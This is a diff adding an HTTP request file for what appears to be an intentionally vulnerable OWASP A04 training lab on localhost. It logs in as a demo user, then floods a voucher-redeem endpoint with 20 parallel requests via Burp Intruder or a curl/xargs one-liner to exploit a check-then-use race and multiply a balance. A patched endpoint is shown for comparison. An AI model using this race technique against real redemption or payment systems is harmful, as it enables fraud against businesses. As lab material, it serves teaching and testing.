@@ -1,0 +1,45 @@
+### A04 — Insecure Design (voucher TOCTOU race)
+### You must be logged in. Get a session cookie first via /a01/login.
+
+@host = 127.0.0.1:3000
+
+### 1. Login (saves session cookie)
+# @name login
+POST http://{{host}}/a01/login HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+
+username=alice&password=password123
+
+### 2. Reset voucher state (used=0, balance=0)
+GET http://{{host}}/a04/reset-vouchers HTTP/1.1
+Host: {{host}}
+
+### 3. Send the SAME redeem request 20x in parallel.
+###    Sequentially in REST Client: open Burp Intruder -> Pitchfork with 1 marker
+###    and a Null Payloads list of 20 entries against this exact request.
+POST http://{{host}}/a04/redeem HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+Cookie: {{login.response.headers.Set-Cookie}}
+
+code=FREE100
+
+### 4. Check the (multiplied) balance
+GET http://{{host}}/a04/balance HTTP/1.1
+Host: {{host}}
+Cookie: {{login.response.headers.Set-Cookie}}
+
+### 5. Patched — same flood now credits exactly $100.00 once
+POST http://{{host}}/a04/patched/redeem HTTP/1.1
+Host: {{host}}
+Content-Type: application/x-www-form-urlencoded
+Cookie: {{login.response.headers.Set-Cookie}}
+
+code=FREE500
+
+# Shell version (best for race conditions):
+#   curl -c c.txt -d 'username=alice&password=password123' http://127.0.0.1:3000/a01/login
+#   curl -b c.txt http://127.0.0.1:3000/a04/reset-vouchers
+#   seq 20 | xargs -n1 -P20 -I{} curl -s -b c.txt -X POST -d 'code=FREE100' http://127.0.0.1:3000/a04/redeem
+#   curl -b c.txt http://127.0.0.1:3000/a04/balance
